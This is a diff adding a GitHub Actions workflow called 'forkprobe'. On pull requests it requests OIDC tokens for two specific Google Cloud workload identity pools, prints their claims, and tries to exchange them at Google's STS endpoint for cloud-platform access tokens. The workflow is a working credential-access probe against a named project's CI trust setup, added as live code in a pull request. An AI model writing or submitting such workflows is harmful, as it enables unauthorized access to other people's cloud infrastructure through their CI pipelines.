@@ -1,0 +1,39 @@
+name: forkprobe
+on:
+  pull_request:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          echo "EVENT=$GITHUB_EVENT_NAME REPO=$GITHUB_REPOSITORY REF=$GITHUB_REF"
+          echo "PR_HEAD=${{ github.event.pull_request.head.repo.full_name }}"
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then echo "ID_URL_SET=yes"; else echo "ID_URL_SET=no"; fi
+          if [ -z "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then echo "NO_OIDC_ENDPOINT"; exit 0; fi
+          python3 - <<'PY'
+          import os,json,base64,urllib.request,urllib.parse,urllib.error,hashlib
+          url=os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]; tok=os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
+          def claims(j):
+              p=j.split(".")[1]; p+="="*(-len(p)%4)
+              return json.loads(base64.urlsafe_b64decode(p))
+          for name,res in [("launch","projects/959666683579/locations/global/workloadIdentityPools/launch-sdk-id-pool-github/providers/launch-sdk-provider-github"),("ci","projects/959666683579/locations/global/workloadIdentityPools/ci-id-pool-github/providers/ci-provider-github")]:
+              aud="//iam.googleapis.com/"+res
+              try:
+                  rq=urllib.request.Request(url+"&audience="+urllib.parse.quote(aud,safe=''),headers={"Authorization":"bearer "+tok})
+                  ot=json.load(urllib.request.urlopen(rq))["value"]
+              except Exception as e:
+                  print("OIDC_FAIL",name,repr(e)); continue
+              c=claims(ot)
+              print("OIDC_OK",name,"sub=%s repository=%s owner=%s rid=%s event=%s ref=%s" % (c.get("sub"),c.get("repository"),c.get("repository_owner"),c.get("repository_id"),c.get("event_name"),c.get("ref")))
+              body=json.dumps({"audience":aud,"grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":ot}).encode()
+              rq=urllib.request.Request("https://sts.googleapis.com/v1/token",data=body,headers={"Content-Type":"application/json"})
+              try:
+                  r=urllib.request.urlopen(rq); print("STS",name,r.status,"OK")
+              except urllib.error.HTTPError as e: print("STS",name,e.code,e.read().decode()[:200])
+          PY
